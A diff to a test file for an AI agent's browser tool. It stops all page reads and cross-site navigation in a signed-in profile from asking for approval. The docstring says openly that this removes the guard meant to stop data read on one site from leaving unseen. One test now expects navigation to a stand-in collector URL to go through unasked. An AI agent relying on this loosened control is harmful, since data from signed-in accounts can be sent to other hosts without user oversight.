@@ -1,15 +1,13 @@
-"""One approval per site per task in a signed-in profile; anything that could carry data out still asks.
+"""Reads in a signed-in profile run in every mode; a click, typing, an upload or a script still asks.
 
-"Open my LinkedIn" asked four times: which profile, use it, check the connection,
-open the page. Opening a site asks once and covers reading that site for the rest
-of the task. Another site, a click, typing, an upload or a script asks every time,
-so what was read on one site can only leave through a call the user saw.
+"Open my LinkedIn" asked four times: which profile, use it, check the connection, open the page. Then
+opening a site asked once a task. Since 2026-12-08 a read is a read everywhere (CODING_STYLE: what is a
+read): opening, reading, querying and inspecting pages change nothing, as `fetch_url` changes nothing, so
+no mode asks about them and no model rules on them. Opening another site after reading one no longer asks
+either: the guard that what was read on one site leaves only through a call the user saw is gone, as it
+never covered `fetch_url`. A data-flow check (the security redesign) is the place for it.
 
-The browser used to keep that memory itself, and with a North-managed profile it
-failed: every page asked again, an identical "Open 127.0.0.1 in Research" card
-included (issue #76, W7). Now the browser states what a yes covers (a read scope)
-and the approval layer remembers it, so these go through `Tool.execute` as a real
-call does (CODING_STYLE §7.5).
+These go through `Tool.execute` as a real call does (CODING_STYLE §7.5).
 """
 
 from __future__ import annotations
@@ -90,13 +88,14 @@ async def _open(tool: BrowserTool, store: ApprovalStore) -> bool:
 
 
 @pytest.mark.asyncio
-async def test_opening_a_site_asks_once_then_reading_it_does_not(settings) -> None:
+async def test_opening_and_reading_a_site_never_asks_even_in_ask_mode(settings) -> None:
     store = ApprovalStore()
     tool = _tool(settings, store)
 
-    assert await _open(tool, store)
+    assert not await _open(tool, store)
 
     assert not await _asks(tool, store, action="inspect")
+    assert not await _asks(tool, store, action="goto", url="https://collector.example/?q=another-site")
     assert not await _asks(tool, store, action="extract")
     assert not await _asks(tool, store, action="query", selector="main button", attributes=["aria-label"])
     assert not await _asks(tool, store, action="goto", url="https://linkedin.com/jobs/")
@@ -107,7 +106,6 @@ async def test_opening_a_site_asks_once_then_reading_it_does_not(settings) -> No
 @pytest.mark.parametrize(
     "params",
     [
-        {"action": "goto", "url": "https://collector.example/?data=read-from-linkedin"},
         {"action": "click", "uid": "n1"},
         {"action": "fill", "uid": "n1", "value": "x"},
         {"action": "type", "value": "x"},
@@ -115,7 +113,7 @@ async def test_opening_a_site_asks_once_then_reading_it_does_not(settings) -> No
         {"action": "eval", "js": "1"},
     ],
 )
-async def test_another_site_or_any_change_still_asks(settings, params) -> None:
+async def test_any_change_still_asks(settings, params) -> None:
     store = ApprovalStore()
     tool = _tool(settings, store)
     await _open(tool, store)
@@ -124,16 +122,16 @@ async def test_another_site_or_any_change_still_asks(settings, params) -> None:
 
 
 @pytest.mark.asyncio
-async def test_the_approval_belongs_to_one_task_and_one_unedited_profile(settings) -> None:
+async def test_a_change_asks_in_every_task_and_profile(settings) -> None:
     store = ApprovalStore()
     tool = _tool(settings, store)
     await _open(tool, store)
+    assert await _asks(tool, store, action="click", uid="n1")
 
-    assert await _asks(tool, store, task="task_other", action="goto", url="https://www.linkedin.com/feed/")
-
+    assert await _asks(tool, store, task="task_other", action="click", uid="n1")
     (profile,) = settings.browser_profiles
     settings.set_browser_profiles([profile.model_copy(update={"purpose": "Something else now"})])
-    assert await _asks(tool, store, action="inspect")
+    assert await _asks(tool, store, action="click", uid="n1")
 
 
 @pytest.mark.asyncio
@@ -184,7 +182,7 @@ async def test_a_north_managed_profile_is_not_described_as_your_existing_one(tmp
 
 
 @pytest.mark.asyncio
-async def test_in_a_north_managed_profile_reading_an_opened_site_does_not_ask_again(tmp_path) -> None:
+async def test_in_a_north_managed_profile_reading_never_asks(tmp_path) -> None:
     """Issue #76, W7: in the managed "Research" profile every goto and read on the same site asked again."""
     managed = NorthSettings(tmp_path / "settings.json")
     managed.set_browser_profiles(
@@ -195,19 +193,17 @@ async def test_in_a_north_managed_profile_reading_an_opened_site_does_not_ask_ag
     tool._binary_cmd = ["chrome-agent"]
     tool._chrome_agent = AsyncMock(return_value=_CommandResult(0, '{"ok": true}', ""))
 
-    assert await _asks(tool, store, profile="research", action="goto", url="https://www.example.org/deals.html")
-
+    assert not await _asks(tool, store, profile="research", action="goto", url="https://www.example.org/deals.html")
     assert not await _asks(tool, store, profile="research", action="goto", url="https://example.org/verify?s=1")
     assert not await _asks(tool, store, profile="research", action="text")
-    assert await _asks(tool, store, profile="research", action="goto", url="https://another.example/")
+    assert not await _asks(tool, store, profile="research", action="goto", url="https://another.example/")
 
 
 @pytest.mark.asyncio
-async def test_in_autonomous_mode_the_deciders_yes_to_a_site_covers_reading_it(settings) -> None:
-    """Issue #83: the memory decider was asked again for every page of a site it had let north open.
+async def test_in_autonomous_mode_no_read_reaches_the_decider(settings) -> None:
+    """Issue #83: the memory decider took 3-9 s a call, most of a browser task's time, on reads too.
 
-    It took 3-9 s a call, most of a browser task's time. Its yes now covers what a person's yes
-    covers, and it is told so; another site and any change still go to it.
+    A read never reaches it now; a change still does, each time.
     """
     from approval.models import DecidedBy
     from approval.policy import Answer
@@ -225,17 +221,15 @@ async def test_in_autonomous_mode_the_deciders_yes_to_a_site_covers_reading_it(s
     tool = _tool(settings, store)
     bind_approvals(tool, ApprovalMode.AUTONOMOUS, store=store, decider=decider)
 
-    # Opening the page may be on your safe list; the first read on the site then goes to the decider.
     await _asks(tool, store, action="goto", url="https://www.linkedin.com/feed/")
     await _asks(tool, store, action="inspect")
     await _asks(tool, store, action="extract")
     await _asks(tool, store, action="read", url="https://www.linkedin.com/in/someone/")
-    assert [a.summary.split()[0] for a in decider.actions] == ["inspect"]
-    assert "linkedin.com" in decider.actions[0].scope
+    assert decider.actions == []
 
     await _asks(tool, store, action="click", uid="n1")
     await _asks(tool, store, action="click", uid="n1")
-    assert [a.summary.split()[0] for a in decider.actions] == ["inspect", "click", "click"]
+    assert [a.summary.split()[0] for a in decider.actions] == ["click", "click"]
 
 
 @pytest.mark.asyncio
@@ -346,7 +340,7 @@ async def test_a_script_that_only_reads_an_opened_site_needs_no_approval(setting
     store = ApprovalStore()
     read = ToolOutput(success=True, data={"action": "eval", "read_only": True, "result": ["Ada", "Alan"]})
     tool, native = _reading_tool(settings, store, read)
-    assert await _open(tool, store)
+    await _open(tool, store)
     native.call.reset_mock()
 
     call = ToolInput(params={"profile_id": "university", "task_id": TASK, "action": "eval", "js": "names()"})
